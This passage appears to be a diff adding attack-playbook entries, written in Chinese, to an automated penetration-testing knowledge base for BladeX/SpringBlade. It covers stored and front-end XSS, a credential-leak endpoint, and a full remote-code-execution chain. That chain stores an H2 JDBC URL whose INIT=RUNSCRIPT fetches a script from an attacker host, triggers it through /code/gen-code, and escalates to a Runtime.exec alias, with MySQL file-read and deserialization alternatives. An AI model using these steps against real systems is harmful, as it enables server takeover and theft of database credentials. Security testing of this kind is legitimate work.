+      - "版本落在 4.8.x"
+
+    probe:
+      - id: s1
+        title: 提交无害载荷
+        action: "以普通账号 POST /api/blade-desk/notice/submit，content 里放 <script>window.__xss_probe__=1</script> 这类无副作用探针"
+        expect: "提交成功"
+      - id: s2
+        title: 确认原样存储
+        action: "GET /api/blade-desk/notice/list 或公告详情接口，检查 content 是否原样返回未被转义"
+        expect: "content 中保留了脚本标签原文"
+      - id: s3
+        title: 判定触发方
+        action: "确认公告由哪个角色的用户在后台查看（管理端列表）"
+        expect: "明确该载荷会在谁的上游执行"
+
+    success_criteria:
+      - "提交的脚本内容在存储侧未被转义，回读原样可见"
+
+    grants:
+      - cap: auth.session_admin
+        scope: asset
+
+    evidence_template: |
+      接口: /api/blade-desk/notice/submit
+      载荷: <content 片段>
+      回读: <列表/详情接口返回的原文>
+      触发方: <查看该公告的角色>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-36763
+
+  # ------------------------------------------------------------------
+  - entry: bladex_iframe_url_xss
+    name: 前端 AvueIframe 组件 url 参数 XSS
+    surface: other
+    cves: [CVE-2026-134924]
+    severity_hint: medium
+
+    # 纯前端利用面：不扩展服务端能力面，因此 grants 为空。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=3.0.0 <5.0.3"]
+    unknown_version_policy: probe
+
+    detect:
+      - "前端源码含 src/components/iframe/main.vue 的 AvueIframe 组件"
+      - "版本落在 5.0.x 及以前"
+
+    probe:
+      - id: s1
+        title: 拿到前端源码
+        action: "抓取主 JS chunk，定位 AvueIframe 组件的 url 属性如何被使用（iframe src / v-html / 事件拼接）"
+        expect: "拿到组件代码与可构造的 URL 形态"
+      - id: s2
+        title: 构造无害载荷
+        action: "构造带无害探针的 iframe URL（如 about:blank + onload 标记），通过前端路由进入该组件"
+        expect: "载荷在页面上下文中被执行"
+      - id: s3
+        title: 影响面判定
+        action: "确认该 XSS 是否能读取同源数据（如 localStorage 里的 Token）"
+        expect: "影响面结论明确（能否取到 Token）"
+
+    success_criteria:
+      - "构造的 url 参数在前端上下文中触发了脚本执行"
+
+    # 纯前端 XSS 不带来服务端能力面，故不授予新能力。
+    grants: []
+
+    evidence_template: |
+      组件: src/components/iframe/main.vue (AvueIframe)
+      载荷 URL: <payload>
+      触发效果: <脚本执行的可观测结果>
+      版本: <version_or_unknown>
+      CVE 归因: <按 vulns/bladex.jsonl 的区间命中哪个编号写哪个>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2026-134924
+
+  # ------------------------------------------------------------------
+  - entry: bladex_develop_datasource_jdbc_url
+    name: blade-develop 数据源管理写入任意 JDBC 连接串（H2 INIT 触发命令执行）
+    surface: rce
+    # 暂无对应 CVE 编号：这是 BladeX 自身「数据源管理 + 代码生成」的组合误用，
+    # 不属于某个已公开的 CVE 记录。按本包的约定，报告里写「利用面存在」，
+    # 不硬套编号。
+    cves: []
+    severity_hint: critical
+
+    # 代码级依据（已核对上游源码）：
+    #   1) Datasource 实体字段可由请求体控制：driverClass / url / username / password；
+    #   2) DatasourceController 的 /datasource/save、/submit 只落库，不建连接；
+    #   3) 真正建连接的是 CodeController 的 /code/gen-code ——
+    #      它把 datasource.getUrl() 交给 MyBatis-Plus 的
+    #      FastAutoGenerator.create(url, username, password)，
+    #      服务端 DriverManager 会用这个连接串去连库；
+    #   4) 连接串里带 H2 的 INIT= 就会在连上瞬间执行 SQL，
+    #      CREATE ALIAS ... AS $$ Runtime.exec $$ 即可命令执行。
+    # 因此前置是「管理员会话」——/code/gen-code 从 v3.7.0 起一直是
+    # 类级 @PreAuth(HAS_ROLE_ADMIN)；/datasource/* 在 ≤4.7.0 无鉴权、
+    # ≥4.8.0 才是类级 @PreAuth(HAS_ROLE_ADMIN)。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_admin
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=3.7.0 <5.2.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "网关存在 blade-develop 路由（/api/blade-develop/** 可达）"
+      - "GET /api/blade-develop/datasource/list 返回 200（未登录时返回鉴权失败也算可达）"
+      - "响应或报错中出现 blade_datasource / 数据源配置表 字样"
+      - "代码生成接口存在：/api/blade-develop/code/gen-code"
+
+    probe:
+      - id: s1
+        title: 确认数据源接口的鉴权强度
+        action: "先用普通会话 GET /api/blade-develop/datasource/list，再换管理员会话各试一次"
+        expect: "普通会话也能拿到 200 且返回数据源列表 → 版本落在 ≤4.7.0（该控制器无 @PreAuth）；普通会话被拒 → ≥4.8.0，需管理员会话"
+      - id: s2
+        title: 落一条可控连接串的数据源
+        action: "POST /api/blade-develop/datasource/submit，body 含 driverClass=org.h2.Driver、url=jdbc:h2:mem:probe;INIT=RUNSCRIPT FROM 'http://<attacker_host>:<port>/p.sql'、username=sa、password 空；记录返回的 id"
+        expect: "返回保存成功并带回 id"
+      - id: s3
+        title: 让服务端真的去连这个库
+        action: "建一条代码生成记录指向该 datasourceId（POST /api/blade-develop/code/submit），再 POST /api/blade-develop/code/gen-code?ids=<id>&system=saber3"
+        expect: "接口触发建连动作（成功或报错均说明连接被尝试）"
+      - id: s4
+        title: 确认服务端执行了 INIT
+        action: "观察我方监听器是否收到 GET /p.sql，脚本内容先只写无害标记（如建表插一行）"
+        expect: "我方 <attacker_host>:<port> 收到来自目标 IP 的 GET /p.sql"
+      - id: s5
+        title: 升级为命令执行
+        action: "把 p.sql 换成 CREATE ALIAS SHELLEXEC AS $$ ... Runtime.getRuntime().exec(...) ... $$; CALL SHELLEXEC('id');，重跑 s2–s4"
+        expect: "命令输出回显到响应或日志"
+      - id: s6
+        title: 隔离确认
+        action: "把脚本路径换成随机不存在的文件名重跑一次"
+        expect: "无请求（排除我方网络/代理造成的假阳性）"
+      - id: s7
+        title: 无 H2 驱动时的等价手法
+        action: "若 classpath 无 org.h2.Driver，改用驱动自带的连接串参数：mysql 的 allowLoadLocalInfile=true 指向我方伪 MySQL 服务器读文件；或 autoDeserialize 走反序列化"
+        expect: "读出目标文件内容或触发反序列化执行"
+
+    success_criteria:
+      - "目标主动向我们的地址发起请求，且请求 URL 与本次唯一标记一致"
+      - "命令输出真实回显到会话（id / whoami / hostname 的内容）"
+
+    # 授予 input.jdbc_url 是关键：它会解锁 h2 知识包里的
+    # jdbc_url_init_runscript 条目（该条目前置正是 input.jdbc_url@asset）。
+    grants:
+      - cap: input.jdbc_url
+        scope: asset
+      - cap: exec.cmd
+        scope: host
+      - cap: net.outbound_http
+        scope: asset
+
+    evidence_template: |
+      数据源 id: <datasource_id>
+      连接串: jdbc:h2:mem:probe;INIT=RUNSCRIPT FROM 'http://<attacker_host>:<port>/p.sql'
+      触发接口: POST /api/blade-develop/code/gen-code?ids=<id>&system=saber3
+      回连证据: 我方 <attacker_host>:<port> 收到来自 <target_ip> 的 GET /p.sql
+      命令输出: <id 输出原文>
+      执行位置: 目标容器内的 java 进程（blade-develop 容器，docker-compose 中该服务 privileged: true）
+      版本: <version_or_unknown>
+      CVE 归因: 无对应 CVE 编号（产品特性被误用）
+
+    references:
+      - https://github.com/chillzhuang/SpringBlade/blob/master/blade-ops/blade-develop/src/main/java/org/springblade/develop/controller/DatasourceController.java
+      - https://github.com/chillzhuang/SpringBlade/blob/master/blade-ops/blade-develop/src/main/java/org/springblade/develop/controller/CodeController.java
+      - https://github.com/chillzhuang/blade-tool/blob/master/blade-starter-develop/src/main/java/org/springblade/develop/support/BladeCodeGenerator.java
+      - https://github.com/chillzhuang/SpringBlade/issues/36
+      - https://www.h2database.com/html/features.html
+
+  # ------------------------------------------------------------------
+  - entry: bladex_develop_datasource_leak
+    name: blade-develop 数据源配置读取（数据库账号口令泄露）
+    surface: info_leak
+    cves: []
+    severity_hint: high
+
+    # 版本依据（逐个 tag 核对过 DatasourceController 的 @PreAuth 数量）：
+    #   v3.7.0、v4.0.0–v4.7.0 → 控制器上没有任何 @PreAuth，
+    #   任意登录会话即可读写 blade_datasource 表；
+    #   v4.8.0 起 → 类级 @PreAuth(RoleConstant.HAS_ROLE_ADMIN)。
+    # 表里存的是 driverClass / url / username / password 明文。
+    requires:
+      all_of:
+        - cap: net.http_service
+          scope: asset
+        - cap: auth.session_user
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: bladex
+        ranges: [">=3.7.0 <4.8.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "GET /api/blade-develop/datasource/list 用普通会话返回 200（未鉴权版本特征）"
+      - "响应 JSON 中出现 blade_datasource 或 driverClass/url/username/password 字段"
+
+    probe:
+      - id: s1
+        title: 用普通会话拉取数据源列表
+        action: "带一个普通用户会话（Blade-Auth: Bearer <JWT>）GET /api/blade-develop/datasource/list"
+        expect: "返回 200 且含数据源记录"
+      - id: s2
+        title: 取出口令字段
+        action: "检查返回记录里的 username/password/url 字段是否为明文"
+        expect: "拿到明文库账号口令或 JDBC 连接串"
+      - id: s3
+        title: 交叉验证
+        action: "用拿到的连接串尝试连库（或只做握手探测）"
+        expect: "确认这些凭据真实可用"
+
+    success_criteria:
+      - "普通权限会话读到了数据源连接串与口令字段"
+      - "字段内容为明文而非掩码"
+
+    grants:
+      - cap: info.config_file
+        scope: asset
+
+    evidence_template: |
+      接口: GET /api/blade-develop/datasource/list
+      会话权限: 普通用户（非管理员）
+      泄露记录: <name / url / username 的片段>
+      版本: <version_or_unknown>
+      CVE 归因: 无对应 CVE 编号
+
+    references:
+      - https://github.com/chillzhuang/SpringBlade/blob/master/blade-ops/blade-develop/src/main/java/org/springblade/develop/entity/Datasource.java
+      - https://github.com/chillzhuang/SpringBlade/blob/v3.7.1/blade-ops/blade-develop/src/main/java/org/springblade/develop/controller/DatasourceController.java
+      - https://cn-sec.com/archives/2800298.html
